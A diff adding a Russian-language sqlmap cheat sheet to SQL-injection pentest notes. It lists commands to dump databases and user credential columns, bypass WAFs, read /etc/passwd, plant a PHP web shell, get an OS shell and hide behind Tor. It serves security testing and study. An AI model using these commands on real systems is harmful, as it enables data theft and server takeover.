@@ -215,6 +215,95 @@ true/false (или delay/no-delay) по одному символу за раз 
 передаётся в `sqlmap` (`--technique=B` для boolean, `--technique=T` для
 time-based) для автоматизации шагов 2-5.
 
+## sqlmap — справочник
+
+### Базовый запуск
+```bash
+# GET-параметр (звёздочка не нужна, если параметров в URL несколько — sqlmap
+# тестирует все; чтобы указать явно — p=<name>)
+sqlmap -u "http://target.com/page.php?id=1"
+
+# Полный фарм по уже найденной уязвимости: все БД, дамп всего, в 10 потоков
+sqlmap -u "http://target/?id=1" --batch --dbs --dump-all --threads=10
+
+# POST-форма логина
+sqlmap -u "http://target/login" --data="u=admin&p=x" --level=3 --risk=2 --dbs
+
+# Из файла запроса (Burp/ZAP, Save item / Copy to file)
+sqlmap -r request.txt
+
+# Через прокси (например, Burp, чтобы видеть трафик живьём)
+sqlmap -u "http://target.com/?id=1" --proxy="http://127.0.0.1:8080"
+```
+`--batch` — не задавать вопросов, использовать ответы по умолчанию (нужно
+почти всегда при автоматизации/скриптах). `--level`/`--risk` (1-5/1-3) —
+сколько точек инъекции и сколько потенциально опасных пейлоадов пробовать;
+дефолт (1/1) часто пропускает инъекции в заголовках/cookie и более редкие
+техники — поднимать до 3-5/2-3, если дефолт ничего не нашёл.
+
+### Точка инъекции — заголовки / cookie / звёздочка
+```bash
+# Инъекция в произвольном заголовке
+sqlmap -u "http://target/" --headers="X-Forwarded-For: *"
+
+# Инъекция в cookie
+sqlmap -u "http://target/" --cookie="PHPSESSID=abc123"
+sqlmap -u "http://target/" --headers="X-Forwarded-For: 127.0.0.1"
+
+# Звёздочка (*) — явно указать позицию инъекции внутри значения, если
+# sqlmap сам не находит нужный параметр
+sqlmap -u "http://target/" --cookie="id=1*" --dbs
+```
+
+### Enumeration (после подтверждения инъекции)
+```bash
+sqlmap -u "URL" -f --banner                        # баннер/версия СУБД
+sqlmap -u "URL" --current-user --current-db --is-dba
+sqlmap -u "URL" --dbs                               # список БД
+sqlmap -u "URL" -D dbname --tables                  # таблицы в БД
+sqlmap -u "URL" -D dbname -T users --columns        # колонки таблицы
+sqlmap -u "URL" -D dbname -T users --dump           # дамп всей таблицы
+sqlmap -u "URL" -D dbname -T users -C username,password --dump  # конкретные колонки
+```
+
+### Техника/скорость
+```bash
+--technique=B      # форсировать boolean-blind (когда канал уже подтверждён вручную)
+--technique=T       # форсировать time-based
+--random-agent --delay=1    # случайный User-Agent + задержка между запросами (обход простого rate-limit/WAF)
+```
+
+### Обход WAF — tamper-скрипты
+```bash
+--tamper=space2comment          # пробелы → /**/
+--tamper=between                # > и < → BETWEEN
+--tamper=randomcase             # СлУчАйНыЙ регистр ключевых слов
+--tamper=charencode             # URL-кодирование
+--tamper=base64encode           # payload в base64
+--tamper=modsecurityversioned   # обход ModSecurity
+--tamper=apostrophemask         # ' → %EF%BC%87 (полноширинный апостроф)
+
+sqlmap --tamper=space2comment,charencode,randomcase -u "URL"  # цепочка
+sqlmap --list-tampers                                          # полный список
+```
+
+### Файлы и RCE через СУБД (нужны соответствующие привилегии на сервере)
+```bash
+sqlmap -u "URL" --file-read=/etc/passwd
+sqlmap -u "URL" --file-write=shell.php --file-dest=/var/www/html/shell.php
+sqlmap -u "URL" --os-shell                 # интерактивный shell через SQL (нужны права на запись + известный веб-путь)
+sqlmap -u "URL" --os-cmd="whoami"          # разовая команда ОС
+sqlmap -u "URL" --sql-query="SELECT @@version"   # произвольный SQL-запрос
+```
+
+### Через Tor / сохранение результатов
+```bash
+sqlmap -u "URL" --tor --tor-type=SOCKS5 --check-tor   # проверка, что трафик реально идёт через Tor
+sqlmap -u "URL" --output-dir=./results                # свой каталог вывода (по умолчанию ~/.sqlmap/output/<host>/)
+sqlmap -u "URL" -D db -T users --dump --csv           # дамп в CSV
+sqlmap -u "URL" --resume                              # продолжить прерванную сессию (по данным в output-dir)
+```
+
 ## Чтение/запись файлов (MySQL, нужен `FILE` privilege + `secure_file_priv` не ограничен)
 ```sql
 -- Чтение
